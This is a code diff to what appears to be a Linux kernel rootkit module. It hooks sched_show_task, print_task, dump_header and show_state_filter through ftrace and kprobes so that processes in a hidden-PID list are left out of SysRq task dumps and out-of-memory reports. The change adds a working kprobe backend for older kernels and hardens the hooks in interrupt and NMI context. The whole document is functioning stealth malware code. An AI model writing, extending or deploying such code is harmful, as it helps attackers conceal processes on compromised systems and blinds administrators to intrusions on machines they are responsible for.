@@ -8,6 +8,7 @@ static inline unsigned long mm_pgtables_bytes(struct mm_struct *mm)
 #endif
 #include "../ftrace/hook_helper.h"
 #include "../include/hidden_pids.h"
+#include <linux/nmi.h>
 
 static void (*orig_sched_show_task)(struct task_struct *p);
 static void (*orig_dump_header)(void *oc, struct task_struct *p);
@@ -33,7 +34,9 @@ static notrace bool is_task_hidden_fast(struct task_struct *p)
     rcu_read_lock();
     parent = rcu_dereference(p->real_parent);
     while (parent) {
-        if (unlikely(++guard > 4096))
+        struct task_struct *next;
+
+        if (unlikely(++guard > 1024))
             break;
 
         if (parent == p || parent->pid <= 1)
@@ -45,7 +48,10 @@ static notrace bool is_task_hidden_fast(struct task_struct *p)
             return true;
         }
 
-        parent = rcu_dereference(parent->real_parent);
+        next = rcu_dereference(parent->real_parent);
+        if (next == parent)
+            break;      /* kthreadd self-parent: don't spin 4096 times */
+        parent = next;
     }
     rcu_read_unlock();
 
@@ -56,6 +62,10 @@ static notrace void hook_sched_show_task(struct task_struct *p)
 {
     if (unlikely(!orig_sched_show_task || !p))
         return;
+    if (unlikely(in_interrupt() || in_nmi())) {
+        orig_sched_show_task(p);
+        return;
+    }
 
     if (likely(hidden_pid_count() == 0 && child_pid_count() == 0)) {
         orig_sched_show_task(p);
@@ -72,6 +82,10 @@ static notrace void hook_print_task_isra(void *m, void *rq, struct task_struct *
 {
     if (unlikely(!orig_print_task_isra || !p))
         return;
+    if (unlikely(in_interrupt() || in_nmi())) {
+        orig_print_task_isra(m, rq, p);
+        return;
+    }
 
     if (likely(hidden_pid_count() == 0 && child_pid_count() == 0)) {
         orig_print_task_isra(m, rq, p);
@@ -144,6 +158,10 @@ static notrace void hook_dump_header(void *oc, struct task_struct *p)
 {
     if (unlikely(!orig_dump_header))
         return;
+    if (unlikely(in_interrupt() || in_nmi())) {
+        orig_dump_header(oc, p);
+        return;
+    }
 
     if (likely(hidden_pid_count() == 0 && child_pid_count() == 0)) {
         orig_dump_header(oc, p);
@@ -160,19 +178,64 @@ static struct ftrace_hook hooks[] = {
     HOOK("print_task.isra.0", hook_print_task_isra, &orig_print_task_isra),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/* <4.17 kprobe backend. A kprobe on sched_show_task itself truncates the
+ * show_state_filter() loop on 3.10 (even a no-op pre_handler stopped the
+ * dump after ~62 tasks, losing the control row and everything after it).
+ * Instead hook show_state_filter() once: when hidden tasks exist, run the
+ * same task walk ourselves and call the resolved sched_show_task() only for
+ * visible tasks; otherwise pass through to the original. */
+static void (*nch_sched_show_task_fn)(struct task_struct *);
+static void (*nch_debug_show_all_locks_fn)(void);
+
+static notrace int hook_dump_header_kp(struct pt_regs *regs)
+{
+    (void)regs;
+    if (unlikely(in_interrupt() || in_nmi()))
+        return 0;
+    if (likely(hidden_pid_count() == 0 && child_pid_count() == 0))
+        return 0;
+    return NCH_HIDE_ZERO;
+}
+
+static notrace int hook_show_state_filter_kp(struct pt_regs *regs)
+{
+    unsigned long state_filter = (unsigned long)regs->di;
+    struct task_struct *g, *p;
+
+    if (unlikely(in_interrupt() || in_nmi()) || !nch_sched_show_task_fn)
+        return 0;
+    if (likely(hidden_pid_count() == 0 && child_pid_count() == 0))
+        return 0;
+
+    pr_info("  task                        PC stack   pid father\n");
+    rcu_read_lock();
+    do_each_thread(g, p) {
+        touch_nmi_watchdog();
+        if (!state_filter || (p->state & state_filter)) {
+            if (!is_task_hidden_fast(p))
+                nch_sched_show_task_fn(p);
+        }
+    } while_each_thread(g, p);
+    rcu_read_unlock();
+    if (!state_filter && nch_debug_show_all_locks_fn)
+        nch_debug_show_all_locks_fn();
+    return NCH_HIDE_ZERO;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("show_state_filter", hook_show_state_filter_kp, NULL),
+    HOOK("dump_header", hook_dump_header_kp, NULL),
+};
 #endif
 
 notrace int sysrq_hook_init(void)
 {
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-    /* kprobe backend: hooks[] gated empty — &hooks[0] OOB-reads garbage
-     * (.name garbage -> kallsyms strcmp NULL oops, live-verified at
-     * sysrq_hook_init+0x14). F4 conversion pending; nothing to install. */
-    return 0;
+    nch_sched_show_task_fn = (void (*)(struct task_struct *))
+        resolve_sym("sched_show_task");
+    nch_debug_show_all_locks_fn = (void (*)(void))
+        resolve_sym("debug_show_all_locks");
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #else
     int err;
     static const char *print_task_candidates[] = {
@@ -211,11 +274,15 @@ notrace int sysrq_hook_init(void)
 
 notrace void sysrq_hook_exit(void)
 {
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
+#else
     if (hook_print_task_installed)
         fh_remove_hook(&hooks[2]);
     if (hook_dump_header_installed)
         fh_remove_hook(&hooks[1]);
     if (hook_sched_show_task_installed)
         fh_remove_hook(&hooks[0]);
+#endif
     synchronize_rcu();
 }
